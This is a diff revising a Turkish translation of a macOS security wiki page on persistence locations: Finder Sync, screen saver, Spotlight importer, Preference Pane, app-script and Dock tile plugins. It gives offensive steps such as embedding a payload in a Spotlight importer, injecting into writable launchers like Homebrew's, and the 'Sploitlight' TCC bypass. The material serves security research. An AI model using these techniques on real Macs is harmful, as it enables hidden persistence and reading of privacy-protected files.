-Bunun çalışması, uyumlu bir uygulamanın sistem renk panelini açmasına ve yüklenmiş seçiciyi seçmesine bağlıdır. [Apple'ın renk paneli kılavuzu](https://developer.apple.com/library/archive/documentation/Cocoa/Conceptual/DrawColor/Tasks/AddingColorPickers.html), eski paket konumlarını açıklar. Yerel bir yol denetimi, eski renk seçici XPC hizmetini buldu; ancak araştırma Mac'inde herhangi bir seçici yüklenmemiş veya yüklenip çalıştırılmamıştı. Yalnızca yola bakarak TCC bypass olduğu sonucuna varmayın.
+Bunun için uyumlu bir uygulamanın sistem renk panelini açması ve yüklenen seçiciyi seçmesi gerekir. [Apple'ın renk paneli kılavuzu](https://developer.apple.com/library/archive/documentation/Cocoa/Conceptual/DrawColor/Tasks/AddingColorPickers.html) eski paket konumlarını açıklar. Yerel bir yol denetiminde eski renk seçici XPC hizmeti bulundu, ancak araştırma Mac'inde yüklü veya yüklenmiş bir seçici yoktu; yalnızca dosya yoluna dayanarak TCC atlatıldığı sonucuna varmayın.
 
-Kitaplığınızı yükleyen ikili dosyanın **oldukça kısıtlayıcı bir sandbox'ı** olduğunu unutmayın: `/System/Library/Frameworks/AppKit.framework/Versions/C/XPCServices/LegacyExternalColorPickerService-x86_64.xpc/Contents/MacOS/LegacyExternalColorPickerService-x86_64`
+Kitaplığınızı yükleyen ikilinin **oldukça kısıtlayıcı bir korumalı alanı** olduğunu unutmayın: `/System/Library/Frameworks/AppKit.framework/Versions/C/XPCServices/LegacyExternalColorPickerService-x86_64.xpc/Contents/MacOS/LegacyExternalColorPickerService-x86_64`
 
 ```bash
 [Key] com.apple.security.temporary-exception.sbpl
@@ -1342,41 +1342,41 @@ Kitaplığınızı yükleyen ikili dosyanın **oldukça kısıtlayıcı bir sand
 			[String] (allow file-read* (extension "com.apple.app-sandbox.read"))
 ```
 
-### Finder Sync Eklentileri
+### <span class="translation-source-anchor" id="finder-sync-plugins"></span>Finder Sync Eklentileri
 
-**Writeup**: [https://theevilbit.github.io/beyond/beyond_0026/](https://theevilbit.github.io/beyond/beyond_0026/)<sup>[[21]](#references)</sup>\
-**Writeup**: [https://objective-see.org/blog/blog_0x11.html](https://objective-see.org/blog/blog_0x11.html)<sup>[[22]](#references)</sup>
+**İnceleme**: [https://theevilbit.github.io/beyond/beyond_0026/](https://theevilbit.github.io/beyond/beyond_0026/)<sup>[[21]](#references)</sup>\
+**İnceleme**: [https://objective-see.org/blog/blog_0x11.html](https://objective-see.org/blog/blog_0x11.html)<sup>[[22]](#references)</sup>
 
-- sandbox'ı atlatmak için kullanışlı: **Hayır, çünkü kendi uygulamanızı çalıştırmanız gerekir**
-- TCC bypass: Etkin uzantının sandbox'ına ve izinlerine bağlıdır; genel bir bypass tespit edilmemiştir.
+- Korumalı alanı atlatmak için kullanışlı mı: **Hayır, çünkü kendi uygulamanızı çalıştırmanız gerekir**
+- TCC atlatma: Etkin uzantının korumalı alanına ve izinlerine bağlıdır; genel bir atlatma yöntemi doğrulanmamıştır.
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-17"></span>Konum
 
 - Belirli bir uygulama
 
-#### Açıklama ve Exploit
+#### <span class="translation-source-anchor" id="description--exploit-1"></span>Açıklama ve istismar
 
-Finder Sync Extension içeren bir uygulama örneği [**burada bulunabilir**](https://github.com/D00MFist/InSync).
+Finder Sync Uzantısı içeren bir uygulama örneğini [**burada bulabilirsiniz**](https://github.com/D00MFist/InSync).
 
-Uygulamalarda `Finder Sync Extensions` bulunabilir. Bu uzantı, çalıştırılacak bir uygulamanın içine yerleştirilir. Ayrıca, uzantının kodunu çalıştırabilmesi için **geçerli bir Apple developer sertifikasıyla imzalanmış** ve **sandbox içinde çalışıyor** olması (rahatlatılmış istisnalar eklenebilse de) ve aşağıdakine benzer bir şeyle kaydedilmesi gerekir:<sup>[[21]](#references)[[22]](#references)</sup>
+Uygulamalarda `Finder Sync Extensions` bulunabilir. Bu uzantı, çalıştırılacak bir uygulamanın içinde yer alır. Ayrıca, uzantının kodunu çalıştırabilmesi için geçerli bir Apple geliştirici sertifikasıyla **imzalanmış** olması ve **korumalı alanda** çalışması (bazı istisnalar gevşetilebilir) ve aşağıdakine benzer bir yöntemle kaydedilmesi gerekir:<sup>[[21]](#references)[[22]](#references)</sup>
 
-Yüklenmiş bir uzantının ayrıca **etkinleştirilmesi** ve ilgili Finder konumu ya da öğesi için çağrılması gerekir; rastgele bir `.appex` bundle'ı yazmak yeterli değildir. [Apple'ın Finder Sync API'si](https://developer.apple.com/documentation/findersync/fifindersynccontroller/isextensionenabled) etkin durumu gösterir. Aşağıdaki `pluginkit` komutları açıkça kayıt ve etkinleştirme işlemlerini gösterir; yalnızca dosyaya dayalı bir otomatik başlatmayı değil. Bu yöntem belgeler üzerinden incelenmiştir; araştırma Mac'ine yeni bir uzantı yüklenmemiş veya etkinleştirilmemiştir.
+Yüklenmiş bir uzantının ayrıca **etkinleştirilmesi** ve ilgili bir Finder konumu veya öğesi için çağrılması gerekir; rastgele bir `.appex` paketi yazmak yeterli değildir. [Apple'ın Finder Sync API'si](https://developer.apple.com/documentation/findersync/fifindersynccontroller/isextensionenabled) etkin durumunu gösterir. Aşağıdaki `pluginkit` komutları, yalnızca dosya üzerinden otomatik başlatmayı değil, açıkça kaydetme ve etkinleştirmeyi gösterir. Bu yöntem belgeler üzerinden incelendi; araştırma Mac'ine yeni bir uzantı yüklenmedi veya etkinleştirilmedi.
 
 ```bash
 pluginkit -a /Applications/FindIt.app/Contents/PlugIns/FindItSync.appex
 pluginkit -e use -i com.example.InSync.InSync
 ```
 
-### Ekran Koruyucu
+### <span class="translation-source-anchor" id="screen-saver"></span>Ekran Koruyucu
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0016/](https://theevilbit.github.io/beyond/beyond_0016/)<sup>[[23]](#references)</sup>\
-Writeup: [https://posts.specterops.io/saving-your-access-d562bf5bf90b](https://posts.specterops.io/saving-your-access-d562bf5bf90b)<sup>[[24]](#references)</sup>
+Yazı: [https://theevilbit.github.io/beyond/beyond_0016/](https://theevilbit.github.io/beyond/beyond_0016/)<sup>[[23]](#references)</sup>\
+Yazı: [https://posts.specterops.io/saving-your-access-d562bf5bf90b](https://posts.specterops.io/saving-your-access-d562bf5bf90b)<sup>[[24]](#references)</sup>
 
-- Sandbox bypass için kullanışlı: [🟠](https://emojipedia.org/large-orange-circle)
-  - Ancak sonunda yaygın bir uygulama sandbox’ında olursunuz
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Korumalı alanı aşmak için kullanışlı: [🟠](https://emojipedia.org/large-orange-circle)
+  - Ancak sonunda genel bir uygulama korumalı alanında olursunuz
+- TCC'yi aşma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-18"></span>Konum
 
 - `/System/Library/Screen Savers`
   - Root gerekir
@@ -1389,11 +1389,11 @@ Writeup: [https://posts.specterops.io/saving-your-access-d562bf5bf90b](https://p
 
 <figure><img src="../images/image (38).png" alt="" width="375"><figcaption></figcaption></figure>
 
-#### Açıklama ve Exploit
+#### <span class="translation-source-anchor" id="description--exploit-2"></span>Açıklama ve İstismar
 
-Xcode’da yeni bir proje oluşturun ve yeni bir **Screen Saver** oluşturmak için şablonu seçin. Ardından kodunuzu ekleyin; örneğin, loglar oluşturmak için aşağıdaki kodu kullanabilirsiniz.<sup>[[23]](#references)[[24]](#references)</sup>
+Xcode'da yeni bir proje oluşturun ve yeni bir **Ekran Koruyucu** oluşturmak için şablonu seçin. Ardından kodunuzu buraya ekleyin; örneğin günlükler oluşturmak için aşağıdaki kodu kullanın.<sup>[[23]](#references)[[24]](#references)</sup>
 
-Projeyi **derleyin** ve `.saver` bundle’ını **`~/Library/Screen Savers`** konumuna kopyalayın. Ardından Screen Saver GUI’sini açın ve üzerine tıklamanız yeterli; çok sayıda log oluşturması gerekir:
+**Derleyin** ve `.saver` paketini **`~/Library/Screen Savers`** konumuna kopyalayın. Ardından Ekran Koruyucu arayüzünü açıp üzerine tıklamanız yeterli; çok sayıda günlük oluşturması gerekir:
 
 ```bash
 sudo log stream --style syslog --predicate 'eventMessage CONTAINS[c] "hello_screensaver"'
@@ -1405,7 +1405,7 @@ Timestamp                       (process)[PID]
 ```
 
 > [!CAUTION]
-> Bu kodu yükleyen binary'nin (`/System/Library/Frameworks/ScreenSaver.framework/PlugIns/legacyScreenSaver.appex/Contents/MacOS/legacyScreenSaver`) entitlements'ında **`com.apple.security.app-sandbox`** bulunduğuna dikkat edin; bu nedenle **ortak uygulama sandbox'ının içinde** olacaksınız.
+> Bu kodu yükleyen ikili dosyanın yetkilendirmelerinde (`/System/Library/Frameworks/ScreenSaver.framework/PlugIns/legacyScreenSaver.appex/Contents/MacOS/legacyScreenSaver`) **`com.apple.security.app-sandbox`** bulunduğuna dikkat edin; bu nedenle **genel uygulama korumalı alanında** olursunuz.
 
 Ekran koruyucu kodu:
 
@@ -1475,39 +1475,39 @@ void custom(int argc, const char **argv) {
 @end
 ```
 
-### Spotlight Plugins
+### <span class="translation-source-anchor" id="spotlight-plugins"></span>Spotlight Eklentileri
 
-writeup: [https://theevilbit.github.io/beyond/beyond_0011/](https://theevilbit.github.io/beyond/beyond_0011/)<sup>[[25]](#references)</sup>
+Yazı: [https://theevilbit.github.io/beyond/beyond_0011/](https://theevilbit.github.io/beyond/beyond_0011/)<sup>[[25]](#references)</sup>
 
-- Sandbox bypass için kullanışlı: [🟠](https://emojipedia.org/large-orange-circle)
-  - Ancak bir application sandbox içinde kalırsınız
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
-  - Sandbox oldukça kısıtlı görünüyor
+- Korumalı alanı aşmak için kullanışlı: [🟠](https://emojipedia.org/large-orange-circle)
+  - Ancak sonunda bir uygulama korumalı alanında olursunuz
+- TCC'yi aşma: [🔴](https://emojipedia.org/large-red-circle)
+  - Korumalı alan oldukça kısıtlı görünüyor
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-19"></span>Konum
 
 - `~/Library/Spotlight/`
-  - **Tetikleyici**: Spotlight plugin'i tarafından yönetilen bir uzantıya sahip yeni bir dosya oluşturulur.
+  - **Tetikleyici**: Spotlight eklentisinin yönettiği bir uzantıya sahip yeni bir dosya oluşturulur.
 - `/Library/Spotlight/`
-  - **Tetikleyici**: Spotlight plugin'i tarafından yönetilen bir uzantıya sahip yeni bir dosya oluşturulur.
-  - Root yetkisi gerekir
+  - **Tetikleyici**: Spotlight eklentisinin yönettiği bir uzantıya sahip yeni bir dosya oluşturulur.
+  - Root gerekli
 - `/System/Library/Spotlight/`
-  - **Tetikleyici**: Spotlight plugin'i tarafından yönetilen bir uzantıya sahip yeni bir dosya oluşturulur.
-  - Root yetkisi gerekir
+  - **Tetikleyici**: Spotlight eklentisinin yönettiği bir uzantıya sahip yeni bir dosya oluşturulur.
+  - Root gerekli
 - `Some.app/Contents/Library/Spotlight/`
-  - **Tetikleyici**: Spotlight plugin'i tarafından yönetilen bir uzantıya sahip yeni bir dosya oluşturulur.
-  - Yeni bir app gerekir
+  - **Tetikleyici**: Spotlight eklentisinin yönettiği bir uzantıya sahip yeni bir dosya oluşturulur.
+  - Yeni uygulama gerekli
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-12"></span>Açıklama ve İstismar
 
-Spotlight, macOS'un yerleşik arama özelliğidir ve kullanıcılara **bilgisayarlarındaki verilere hızlı ve kapsamlı erişim** sağlamak üzere tasarlanmıştır.\
-Bu hızlı arama özelliğini sağlamak için Spotlight, **özel bir veritabanı** tutar ve **çoğu dosyayı ayrıştırarak** bir dizin oluşturur. Böylece dosya adlarında ve içeriklerinde hızlı arama yapılabilir.<sup>[[25]](#references)</sup>
+Spotlight, macOS'un yerleşik arama özelliğidir ve kullanıcılara bilgisayarlarındaki verilere **hızlı ve kapsamlı erişim** sağlamak üzere tasarlanmıştır.\
+Bu hızlı arama olanağını sunmak için Spotlight, **özel bir veritabanı** tutar ve **çoğu dosyayı ayrıştırarak** bir dizin oluşturur; böylece hem dosya adlarında hem de dosya içeriklerinde hızlı arama yapılabilir.<sup>[[25]](#references)</sup>
 
-Spotlight'ın temel mekanizmasında, **'metadata server'** anlamına gelen 'mds' adlı merkezi bir süreç bulunur. Bu süreç, Spotlight hizmetinin tamamını yönetir. Buna ek olarak, farklı dosya türlerini dizine eklemek gibi çeşitli bakım görevlerini yerine getiren birden fazla 'mdworker' daemon'u bulunur (`ps -ef | grep mdworker`). Bu görevler, Spotlight'ın çok çeşitli dosya biçimlerindeki içeriği anlamasını ve dizine eklemesini sağlayan Spotlight importer plugin'leri veya **".mdimporter bundle'ları** sayesinde mümkün olur.
+Spotlight'ın temel mekanizması, 'mds' adlı merkezi bir süreci içerir; bu ad **'üstveri sunucusu'.** ifadesinin kısaltmasıdır. Bu süreç Spotlight hizmetinin tamamını yönetir. Bunu tamamlayan birden fazla 'mdworker' arka plan hizmeti; farklı dosya türlerini dizine ekleme gibi çeşitli bakım görevlerini yerine getirir (`ps -ef | grep mdworker`). Bu görevler, Spotlight'ın çok çeşitli dosya biçimlerindeki içeriği anlamasını ve dizine eklemesini sağlayan Spotlight içe aktarıcı eklentileri, yani **".mdimporter paketleri** aracılığıyla gerçekleştirilir.
 
-Plugin'ler veya **`.mdimporter`** bundle'ları daha önce belirtilen konumlarda bulunur. Yeni bir bundle'ın keşfedilmesi ve bir dosya türüyle eşleşmesi, ayrıca Spotlight'ın eşleşen bir dosyayı gerçekten dizine eklemesi gerekir; yalnızca bir bundle'ı kopyalamak, onun yüklendiğini kanıtlamaz. [Apple'ın MDImporter referansı](https://developer.apple.com/documentation/coreservices/file_metadata/mdimporter), yüklemenin uygun bir dosyadaki değişiklikle bağlantılı olduğunu belirtir. macOS 26'da Spotlight importer'ların çalışması burada test edilmedi.
+Eklentiler veya **`.mdimporter`** paketleri daha önce belirtilen konumlarda bulunur. Yeni bir paket keşfedilmeli ve bir dosya türüyle eşleşmelidir; ayrıca Spotlight'ın eşleşen bir dosyayı gerçekten dizine eklemesi gerekir. Yalnızca paketi kopyalamak, onun yüklendiğini kanıtlamaz. [Apple'ın MDImporter başvuru belgesi](https://developer.apple.com/documentation/coreservices/file_metadata/mdimporter), yüklenmenin uygun bir dosya değişikliğiyle ilişkili olduğunu belirtir. macOS 26'da Spotlight içe aktarıcılarının çalıştırılması burada test edilmemiştir.
 
-Yüklenen tüm `mdimporter`'ları şu komutla **bulmak** mümkündür:
+Çalışan tüm **`mdimporters` öğelerini bulmak mümkündür:**
 
 ```bash
 mdimport -L
@@ -1518,7 +1518,7 @@ Paths: id(501) (
     [...]
 ```
 
-Ve örneğin **/Library/Spotlight/iBooksAuthor.mdimporter**, bu tür dosyaları (diğerlerinin yanı sıra `.iba` ve `.book` uzantılarına sahip olanları) ayrıştırmak için kullanılır:
+Örneğin **/Library/Spotlight/iBooksAuthor.mdimporter** , bu tür dosyaları (diğerlerinin yanı sıra `.iba` ve `.book` uzantılı olanları) ayrıştırmak için kullanılır:
 
 ```json
 plutil -p /Library/Spotlight/iBooksAuthor.mdimporter/Contents/Info.plist
@@ -1557,61 +1557,61 @@ plutil -p /Library/Spotlight/iBooksAuthor.mdimporter/Contents/Info.plist
 ```
 
 > [!CAUTION]
-> Diğer `mdimporter`'ların Plist'ini kontrol ederseniz **`UTTypeConformsTo`** girdisini bulamayabilirsiniz. Bunun nedeni, bunun yerleşik bir _Uniform Type Identifiers_ ([UTI](https://en.wikipedia.org/wiki/Uniform_Type_Identifier)) olması ve uzantı belirtmesinin gerekmemesidir.
+> Diğer `mdimporter` öğelerinin Plist dosyasını incelerseniz **`UTTypeConformsTo`** girdisini bulamayabilirsiniz. Bunun nedeni, bunun yerleşik bir _Uniform Type Identifiers_ ([UTI](https://en.wikipedia.org/wiki/Uniform_Type_Identifier)) olması ve uzantı belirtmesinin gerekmemesidir.
 >
-> Ayrıca, System'in varsayılan plugin'leri her zaman önceliklidir; bu nedenle bir saldırgan yalnızca Apple'ın kendi `mdimporter`'ları tarafından dizine eklenmeyen dosyalara erişebilir.
+> Ayrıca, sistemin varsayılan eklentileri her zaman önceliklidir; bu nedenle saldırgan yalnızca Apple'ın kendi `mdimporters` öğeleri tarafından dizine eklenmeyen dosyalara erişebilir.
 
-Kendi importer'ınızı oluşturmak için şu projeyle başlayabilirsiniz: [https://github.com/megrimm/pd-spotlight-importer](https://github.com/megrimm/pd-spotlight-importer). Ardından adı ve **`CFBundleDocumentTypes`**'ı değiştirin, desteklemek istediğiniz uzantıyı desteklemesi için **`UTImportedTypeDeclarations`** ekleyin ve bunları **`schema.xml`**'e yansıtın.\
-Son olarak, işlenen uzantıya sahip bir dosya oluşturulduğunda payload'ınızı çalıştırması için **`GetMetadataForFile`** fonksiyonunun kodunu **değiştirin**.
+Kendi içe aktarıcınızı oluşturmak için şu projeyle başlayabilirsiniz: [https://github.com/megrimm/pd-spotlight-importer](https://github.com/megrimm/pd-spotlight-importer) ve ardından adı değiştirin, **`CFBundleDocumentTypes`** değerini değiştirin ve desteklemek istediğiniz uzantıyı desteklemesi için **`UTImportedTypeDeclarations`** ekleyin; bunları **`schema.xml`** dosyasına yansıtın.\
+Ardından, işlenen uzantıya sahip bir dosya oluşturulduğunda yükünüzü çalıştırmak için işlevin **`GetMetadataForFile`** kodunu **değiştirin** .
 
-Son olarak, yeni `.mdimporter`'ınızı **build edip önceki üç konumdan birine kopyalayın**. Yüklenip yüklenmediğini **log'ları izleyerek** veya **`mdimport -L`** komutunu çalıştırarak kontrol edebilirsiniz.
+Son olarak, **yeni `.mdimporter` dosyanızı derleyip kopyalayarak** önceki üç konumdan birine yerleştirin. Yüklenip yüklenmediğini **günlükleri izleyerek** veya **`mdimport -L`** komutunu çalıştırarak kontrol edebilirsiniz.
 
 > [!TIP]
-> Importer sandbox'ı çok kısıtlayıcı olsa da `mdworker`, dosyaları **ayrıcalıklı okuma erişimiyle** dizine ekler. Bu nedenle kötü amaçlı bir `.mdimporter`, TCC korumalı konumlardaki (Downloads, Pictures, Desktop, …) dosyaların *içeriğini* okuyabilir ve toplanan metadata'yı herhangi bir TCC istemi olmadan dışarı sızdırabilir — bu, macOS Sequoia 15.4'te yamalanan **"Sploitlight" TCC bypass (CVE-2025-31199)** tekniğidir.<sup>[[55]](#references)</sup>
+> İçe aktarıcı sanal alanı çok kısıtlayıcı olsa da `mdworker`, dosyaları **ayrıcalıklı okuma erişimiyle** indeksler. Kötü amaçlı bir `.mdimporter`, TCC korumalı konumlardaki (İndirilenler, Resimler, Masaüstü, …) dosyaların *içeriğini* okuyabilir ve toplanan üst verileri herhangi bir TCC uyarısı olmadan dışarı sızdırabilir — **"Sploitlight" TCC atlatma (CVE-2025-31199)**; macOS Sequoia 15.4'te giderilmiştir.<sup>[[55]](#references)</sup>
 
-Sistem log'ları yerine korumalı baytları **Darwin notification names** içinde taşıyan farklı macOS 26 tekniği için bkz. [Spotlight importer leakage via Darwin notification names](macos-security-and-privilege-escalation/macos-security-protections/macos-tcc/macos-tcc-bypasses/#spotlight-importer-leakage-via-darwin-notification-names).<sup>[[57]](#references)</sup>
+Korunan baytları sistem günlükleri yerine **Darwin bildirim adlarında** taşıyan, macOS 26'ya özgü farklı teknik için bkz. [Darwin bildirim adları üzerinden Spotlight içe aktarıcı sızıntısı](macos-security-and-privilege-escalation/macos-security-protections/macos-tcc/macos-tcc-bypasses/#spotlight-importer-leakage-via-darwin-notification-names).<sup>[[57]](#references)</sup>
 
-### ~~Tercih Bölmesi~~
+### <span class="translation-source-anchor" id="preference-pane"></span>~~Tercih Bölmesi~~
 
 > [!CAUTION]
-> Bu artık çalışmıyor gibi görünüyor.
+> Görünüşe göre bu artık çalışmıyor.
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0009/](https://theevilbit.github.io/beyond/beyond_0009/)<sup>[[26]](#references)</sup>
+Teknik yazı: [https://theevilbit.github.io/beyond/beyond_0009/](https://theevilbit.github.io/beyond/beyond_0009/)<sup>[[26]](#references)</sup>
 
-- sandbox bypass için kullanışlı: [🟠](https://emojipedia.org/large-orange-circle)
-  - Kullanıcıdan belirli bir eylem gerekir
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Sanal alanı atlatmak için kullanışlı: [🟠](https://emojipedia.org/large-orange-circle)
+  - Belirli bir kullanıcı eylemi gerekiyor
+- TCC atlatma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-20"></span>Konum
 
 - **`/System/Library/PreferencePanes`**
 - **`/Library/PreferencePanes`**
 - **`~/Library/PreferencePanes`**
 
-#### Açıklama
+#### <span class="translation-source-anchor" id="description-5"></span>Açıklama
 
-Bu artık çalışmıyor gibi görünüyor.<sup>[[26]](#references)</sup>
+Görünüşe göre bu artık çalışmıyor.<sup>[[26]](#references)</sup>
 
-### Uygulama Betik Dosyaları
+### <span class="translation-source-anchor" id="application-script-files"></span>Uygulama Betik Dosyaları
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0010/](https://theevilbit.github.io/beyond/beyond_0010/)<sup>[[37]](#references)</sup>
+Teknik yazı: [https://theevilbit.github.io/beyond/beyond_0010/](https://theevilbit.github.io/beyond/beyond_0010/)<sup>[[37]](#references)</sup>
 
-- sandbox bypass için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - Ancak hedeflenen uygulamanın kurulu olması ve kurban tarafından çalıştırılması/kullanılması gerekir
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Sanal alanı atlatmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+  - Ancak hedef uygulamanın yüklenmiş olması ve kurban tarafından çalıştırılıp kullanılması gerekir
+- TCC atlatma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-21"></span>Konum
 
-Kurulu bir uygulama veya aracın gerçekten çalıştırdığı ve saldırganın değiştirebildiği **yorumlanan bir betik**. Dosyanın izinlerini ve çağrıldığı yolu doğrulayın; yalnızca bir `.sh` veya `.py` dosyası bulmak yeterli değildir. Apple'ın [code-signing guide](https://developer.apple.com/library/archive/documentation/Security/Conceptual/CodeSigningGuide/Procedures/Procedures.html) belgesinde, imzalı uygulama paketlerinin betikler de dahil olmak üzere kaynakları mühürlediği belirtilir. Paket içindeki bir betiği düzenlemek bu mührü bozar; paket doğrulandığında değişiklik tespit edilebilir veya engellenebilir. Homebrew'un launcher'ı gibi harici bir betiğin imzalama ve güven davranışı farklıdır. Writeup'taki tarihsel örnekler:
+Yüklü bir uygulamanın veya aracın gerçekten çalıştırdığı ve aktörün değiştirebildiği **yorumlanan bir betik** . Dosya izinlerini ve çağıran yolu doğrulayın; yalnızca bir `.sh` veya `.py` dosyası bulmak yeterli değildir. Apple'ın [kod imzalama kılavuzu](https://developer.apple.com/library/archive/documentation/Security/Conceptual/CodeSigningGuide/Procedures/Procedures.html), imzalı uygulama paketlerinin betikler de dâhil olmak üzere kaynakları mühürlediğini belirtir. Paket içindeki bir betiği düzenlemek bu mührü bozar ve paket doğrulanırken tespit edilebilir veya engellenebilir. Homebrew başlatıcısı gibi harici bir betiğin imzalama ve güven davranışı farklıdır. Yazıdaki tarihsel örnekler şunlardır:
 
-- **`/Applications/Sublime Text.app/Contents/MacOS/sublime.py`** – Eski Sublime Text sürümlerinin kullandığı bir betik; kurulu sürüm için dosyanın ve başlangıçta kullanılıp kullanılmadığının kontrol edilmesi gerekir. Test Mac'inde yoktu.
-- **`/opt/homebrew/bin/brew`** (Apple Silicon) veya **`/usr/local/bin/brew`** (Intel) – Kuruluysa ve saldırgan tarafından yazılabiliyorsa, ilgili `brew` yolu çağrıldığında çalıştırılan bir Bash launcher'ı. Test Mac'inde `/opt/homebrew/bin/brew`, yazılabilir bir Bash betiğiydi; bu, yerel bir gözlemdir ve genel bir Homebrew izin kuralı değildir.
-- **Bir Python uygulama paketi içindeki IDLE'ın `idlemain.py` dosyası** – Yazmak için admin izni gerekebilir, ancak IDLE kullanıcısının kimliğiyle çalışır.
-- **`/Library/Application Support/Wireshark/ChmodBPF/ChmodBPF`** – İlgili `org.wireshark.ChmodBPF` launchd job'u kurulu olduğunda root olarak çalıştırılan tarihsel bir shell betiği. Test Mac'inde betik ve job yoktu.
+- **`/Applications/Sublime Text.app/Contents/MacOS/sublime.py`** – Eski Sublime Text sürümlerinin kullandığı bir betik; dosyanın ve başlangıçta kullanımının yüklü sürüm için denetlenmesi gerekir. Test Mac'inde mevcut değildi.
+- **`/opt/homebrew/bin/brew`** (Apple Silicon) veya **`/usr/local/bin/brew`** (Intel) – yüklüyse ve aktör tarafından yazılabiliyorsa, o `brew` yolu çağrıldığında çalıştırılan bir Bash başlatıcısı. Test Mac'inde `/opt/homebrew/bin/brew` yazılabilir bir Bash betiğiydi; bu, yerel bir gözlemdir; Homebrew için genel bir izin kuralı değildir.
+- Bir Python uygulama paketi içindeki **IDLE'ın `idlemain.py`** dosyası – yazmak için yönetici izni gerekebilir, ancak IDLE kullanıcısının kimliğiyle çalışır.
+- **`/Library/Application Support/Wireshark/ChmodBPF/ChmodBPF`** – ilgili `org.wireshark.ChmodBPF` launchd işi yüklüyken root olarak çalışan tarihsel bir kabuk betiği. Test Mac'inde betik ve iş mevcut değildi.
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-13"></span>Açıklama ve İstismar
 
-Bazı araçlar ve uygulamalar çalışma zamanında yorumlanan betikleri çalıştırır. İmzalama doğrulaması, quarantine ve diğer kontroller izin verirse, yazılabilir bir betiğe eklenen komutlar, betiğin belirli çağırıcısı bir sonraki çalıştığında yürütülebilir. Özgün araştırmada 2019'daki çeşitli kurulumlar gösterilmişti; hedef sürümde bu yolları ve tetikleyicileri yeniden kontrol edin.<sup>[[37]](#references)</sup>
+Bazı araçlar ve uygulamalar çalışma sırasında yorumlanan betikleri çalıştırır. İmza doğrulama, karantina ve diğer denetimler izin verdiği takdirde, yazılabilir bir betiğe eklenen komutlar, betiğin belirli çağıranı bir sonraki çalıştırışında yürütülebilir. Özgün araştırmada 2019'daki çeşitli kurulumlar gösterilmiştir; yollarını ve tetikleyicilerini hedef sürümde yeniden denetleyin.<sup>[[37]](#references)</sup>
 
 ```python
 # Marker-only injection test on a COPY of Homebrew's launcher. The relocated
@@ -1629,26 +1629,26 @@ with tempfile.TemporaryDirectory(prefix='ht-script-copy-') as root:
     print('marker fired:', marker.exists())
 ```
 
-Bu kopyalama testi macOS 26.5.2'de `marker fired: True` sonucunu verdi; orijinal başlatıcıya dokunulmadı. Bu, ekleme noktasının kopyada çalıştığını kanıtlar; değiştirilmiş imzalı bir uygulama paketinin veya gerçek bir Homebrew kurulumunun tüm başlatma kontrollerini geçeceğini değil.
+Bu kopya testi, macOS 26.5.2'de `marker fired: True` sonucunu verdi; özgün başlatıcıya dokunulmadı. Bu, ekleme noktasının kopyada çalıştığını kanıtlar; değiştirilmiş imzalı bir uygulama paketinin veya gerçek bir Homebrew kurulumunun tüm başlatma denetimlerini geçeceğini değil.
 
-### Dock Tile Plugins
+### <span class="translation-source-anchor" id="dock-tile-plugins"></span>Dock Döşeme Eklentileri
 
 Yazı: [https://theevilbit.github.io/beyond/beyond_0032/](https://theevilbit.github.io/beyond/beyond_0032/)<sup>[[38]](#references)</sup>
 
-- Sandbox'ı bypass etmek için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - Eklentiyi bildiren bir uygulamanın Dock tarafından keşfedilmesi/kaydedilmesi ve işlenmesi gerekir.
-  - Plugin, app-sandbox entitlement'ı olmayan ve **library validation devre dışı** bir **Apple-imzalı** yardımcı sürece yüklenir. Atıf yapılan araştırmada bu yardımcı süreç Background Task Management arayüzünde gösterilmemiştir; hedef sürümde görünür olup olmadığı kontrol edilmelidir.
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Sandbox'ı aşmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+  - Eklentiyi tanımlayan, keşfedilmesini/kaydettirilmesini ve Dock tarafından işlenmesini sağlayan bir uygulama gerekir
+  - Eklenti, **Apple imzalı** , uygulama sandbox'ı yetkisi olmayan ve **kitaplık doğrulaması devre dışı bırakılmış** bir yardımcıya yüklenir. Atıf yapılan araştırmada bu yardımcı, Arka Plan Görev Yönetimi arayüzünde gösterilmemiştir; hedef sürümde görünürlüğü denetlenmelidir.
+- TCC'yi aşma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-22"></span>Konum
 
-- **`<App>.app/Contents/PlugIns/<name>.docktileplugin`**; uygulamanın `Info.plist` dosyasındaki **`NSDockTilePlugIn`** anahtarıyla referans verilir. Plugin'in kendi `Info.plist` dosyasında **`NSPrincipalClass`** ayarlanır.
+- **`<App>.app/Contents/PlugIns/<name>.docktileplugin`**, uygulamanın `Info.plist` dosyasında **`NSDockTilePlugIn`** anahtarıyla belirtilir; eklentinin kendi `Info.plist` dosyasında **`NSPrincipalClass`** ayarlanır.
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-14"></span>Açıklama ve İstismar
 
